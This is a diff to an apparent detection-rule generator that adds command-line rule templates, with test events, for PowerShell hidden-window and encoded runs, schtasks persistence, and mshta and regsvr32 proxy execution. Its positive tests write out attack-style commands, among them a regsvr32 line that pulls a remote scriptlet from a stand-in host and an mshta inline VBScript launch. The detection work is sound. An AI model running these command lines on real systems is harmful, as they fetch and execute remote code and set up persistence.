@@ -44,6 +44,7 @@ ABSTAIN_TEXT = {
     "NO_TEMPLATE": "No rule template exists for this finding yet.",
     "SHARED_HOSTING_DOMAIN": "The domain is on shared or public hosting used by many unrelated owners, so an indicator rule would match routine traffic.",
     "NO_WEB_ADDRESS": "certutil's download switch was seen without an http or https address (for example a cache clean-up, a network share or FTP); the rule covers web downloads only.",
+    "OBSERVED_FORM_NOT_COVERED": "The portable rule for this finding would not match the case's own record (an unusual form of the switch, or a variant the rule leaves out on purpose), so none is offered.",
     "ROUTINE_ADMIN_ACTION": "Creating a cloud account is routine onboarding. Without a further discriminator in the evidence, a rule would alert on normal work.",
 }
 _ABSTAIN_BY_RULE = {
@@ -308,12 +309,122 @@ def _cloud_role_candidate(case_id: str, mapping: Any, evidence: list[Any], incid
     return {"rule": rule, "tests": tests, "behaviour": "cloud_privilege_grant", "indicator": False, "evidence": [obs], "victim_values": victim}, None
 
 
+# Command-line findings (DE-0, table-driven): program name plus the switches that make the finding, never a victim value.
+# Each list is a portable subset of the mapping's own pattern; when the case's record is outside that subset, the finding
+# abstains (OBSERVED_FORM_NOT_COVERED) instead of offering a rule that fails its own test.
+SYS32 = "C:\\Windows\\System32\\"
+_CMD_SPECS: dict[str, dict[str, Any]] = {
+    "MAP-T1564.003-POWERSHELL-HIDDEN-WINDOW": {
+        "exes": ("powershell.exe", "pwsh.exe"),
+        "title": "PowerShell Started with a Hidden Window",
+        "description": "Candidate from case evidence: PowerShell was told to hide its window, which keeps a script out of the "
+                       "user's sight. Not covered: extra spaces or tabs between the switch and its value.",
+        "selections": {"selection_switch": {"CommandLine|contains": ["-w hidden", "-win hidden", "-window hidden", "-windowstyle hidden"]}},
+        "falsepositives": ["Management and logon scripts that run PowerShell without a visible window"],
+        "behaviour": "hidden_execution",
+        "positive": ("pwsh.exe", "pwsh -WindowStyle Hidden -NoProfile -File C:\\ProgramData\\task.ps1"),
+        "negatives": [("PowerShell with a normal window", "powershell.exe", "powershell -WindowStyle Normal -File C:\\Scripts\\report.ps1"),
+                      ("A script whose name contains the word hidden", "powershell.exe", "powershell -File C:\\Scripts\\list-hidden-files.ps1"),
+                      ("Another program with the same switch", "launcher.exe", "launcher.exe -w hidden")],
+    },
+    "MAP-T1059.001-POWERSHELL-ENCODED": {
+        "exes": ("powershell.exe", "pwsh.exe"),
+        "title": "PowerShell Given an Encoded Command",
+        "description": "Candidate from case evidence: PowerShell received its command as Base64 text, which hides what it runs "
+                       "from a quick look at the command line. Not covered: tabs or several spaces before the encoded text.",
+        "selections": {"selection_switch": {"CommandLine|contains": ["-e ", "-ec ", "-en ", "-enc ", "-enco ", "-encod ", "-encode ",
+                                                                     "-encoded ", "-encodedcommand "]}},
+        "falsepositives": ["Management agents and installers that pass scripts to PowerShell in encoded form"],
+        "behaviour": "obfuscated_execution",
+        "positive": ("pwsh.exe", "pwsh -NoProfile -EncodedCommand SQBFAFgAIAAoAE4AZQB3AA=="),
+        "negatives": [("Execution policy switch, no encoded text", "powershell.exe", "powershell -ExecutionPolicy Bypass -File C:\\Scripts\\a.ps1"),
+                      ("Plain inline command", "powershell.exe", "powershell -Command Get-Date"),
+                      ("Another program with the same switch", "tool.exe", "tool.exe -enc QUJDREVGR0g=")],
+    },
+    "EP-T1053.005-SCHTASKS-CREATE": {
+        "exes": ("schtasks.exe",),
+        "title": "Scheduled Task Created to Run a Script or From a User-Writable Folder",
+        "description": "Candidate from case evidence: schtasks created a task whose action starts a script interpreter or a "
+                       "program in a user-writable folder, a common way to keep malware running. Tasks for installed software "
+                       "are left out on purpose.",
+        "selections": {"selection_create": {"CommandLine|contains": "/create"},
+                       "selection_action": {"CommandLine|contains": ["powershell", "pwsh", "cmd /c", "cmd.exe /c", "mshta", "wscript",
+                                                                     "cscript", "rundll32", "\\appdata\\", "\\users\\public\\",
+                                                                     "\\temp\\", "\\downloads\\"]}},
+        "falsepositives": ["Administrators scheduling maintenance scripts", "Per-user updaters installed under AppData"],
+        "behaviour": "scheduled_task_persistence",
+        "positive": ("schtasks.exe", "schtasks /create /sc onlogon /tn Updater /tr \"C:\\Users\\dave\\AppData\\Roaming\\upd.exe\""),
+        "negatives": [("Task for installed software", "schtasks.exe", "schtasks /create /sc daily /tn VendorUpdate /tr \"C:\\Program Files\\Vendor\\update.exe\""),
+                      ("Listing tasks", "schtasks.exe", "schtasks /query /fo list"),
+                      ("Another program with similar arguments", "taskhelper.exe", "taskhelper.exe /create powershell")],
+    },
+    "EP-T1218.005-MSHTA-SCRIPT-OR-REMOTE": {
+        "exes": ("mshta.exe",),
+        "title": "Mshta Running Inline Script or a Remote Address",
+        "description": "Candidate from case evidence: mshta.exe was given inline script or a web address, a way to run code "
+                       "through a signed system binary. Local .hta files are left out on purpose, because line-of-business "
+                       "applications use them.",
+        "selections": {"selection_target": {"CommandLine|contains": ["vbscript:", "javascript:", "http://", "https://"]}},
+        "falsepositives": ["Internal web applications launched through mshta from an intranet address"],
+        "behaviour": "proxy_execution",
+        "positive": ("mshta.exe", "mshta.exe vbscript:Execute(\"CreateObject(\"\"WScript.Shell\"\").Run \"\"calc\"\"\")(window.close)"),
+        "negatives": [("Local HTML application", "mshta.exe", "mshta.exe C:\\Program Files\\Vendor\\app.hta"),
+                      ("Mshta with no argument", "mshta.exe", "mshta.exe"),
+                      ("Browser opening a web address", "msedge.exe", "msedge.exe https://intranet.example.com/")],
+    },
+    "EP-T1218.010-REGSVR32-SCRIPTLET": {
+        "exes": ("regsvr32.exe",),
+        "title": "Regsvr32 Loading a Scriptlet or a Remote Address",
+        "description": "Candidate from case evidence: regsvr32.exe was given a scriptlet switch or a web address, a known way "
+                       "to run script through a signed system binary.",
+        "selections": {"selection_target": {"CommandLine|contains": ["/i:", "-i:", "scrobj", "http://", "https://"]}},
+        "falsepositives": ["Installers that register components with an install string"],
+        "behaviour": "proxy_execution",
+        "positive": ("regsvr32.exe", "regsvr32 /s /n /u /i:https://files.example.net/a.sct scrobj.dll"),
+        "negatives": [("Ordinary DLL registration", "regsvr32.exe", "regsvr32 /s C:\\Program Files\\Vendor\\component.dll"),
+                      ("Unregistering a DLL", "regsvr32.exe", "regsvr32 /u /s C:\\Windows\\System32\\old.dll"),
+                      ("Another program with the same switch", "setup.exe", "setup.exe /i:https://x.example/a")],
+    },
+}
+
+
+def _command_line_candidate(case_id: str, mapping: Any, evidence: list[Any], incident_obs: list[Any],
+                            events: tuple[Any, ...] = ()) -> tuple[Optional[dict[str, Any]], Any]:
+    spec = _CMD_SPECS[mapping.rule_id]
+    keys = set(mapping.evidence_keys)
+    hits = [e for e in events if e.event_key in keys and str(e.process_name or "").lower() in spec["exes"] and e.command_line]
+    if not hits:
+        return None, "NO_TEMPLATE"
+    names = list(spec["selections"])
+    rule = _rule(
+        case_id, mapping, title=spec["title"], description=spec["description"] + " Requires analyst review.",
+        logsource={"category": "process_creation", "product": "windows"},
+        detection={"selection_image": {"Image|endswith": ["\\" + x for x in spec["exes"]]}, **spec["selections"],
+                   "condition": " and ".join(["selection_image"] + names)},
+        falsepositives=list(spec["falsepositives"]),
+    )
+    ev = next((e for e in hits if rule_matches(rule, {"Image": SYS32 + e.process_name, "CommandLine": str(e.command_line)})), None)
+    if ev is None:
+        return None, "OBSERVED_FORM_NOT_COVERED"
+    exe, cmd = spec["positive"]
+    tests = [{"name": "Observed in this case (command line from the record)", "kind": "positive", "from_evidence": True,
+              "event": {"Image": SYS32 + str(ev.process_name), "CommandLine": str(ev.command_line)}},
+             {"name": "Another form of the same behaviour", "kind": "positive", "from_evidence": False,
+              "event": {"Image": SYS32 + exe, "CommandLine": cmd}}]
+    tests += [{"name": n, "kind": "negative", "from_evidence": False,
+               "event": {"Image": (SYS32 if x.lower() in spec["exes"] else "C:\\Program Files\\Vendor\\") + x, "CommandLine": c}}
+              for n, x, c in spec["negatives"]]
+    victim = [str(ev.host or "").lower(), str(ev.user or "").lower(), str(ev.command_line or "").lower()]
+    return {"rule": rule, "tests": tests, "behaviour": spec["behaviour"], "indicator": False, "evidence": [ev], "victim_values": victim}, None
+
+
 _TEMPLATES = {
     "MAP-T1547.001-REGISTRY-RUN-KEY": _registry_candidate,
     "MAP-T1566.002-LINK-THEN-DNS": _domain_candidate,
     "EP-T1047-WMI-PROVIDER-SPAWN": _wmi_spawn_candidate,
     "EP-T1105-CERTUTIL-DOWNLOAD": _certutil_download_candidate,
     "MAP-T1098.003-CLOUD-ROLE-ASSIGNED": _cloud_role_candidate,
+    **{rule_id: _command_line_candidate for rule_id in _CMD_SPECS},
 }
 
 
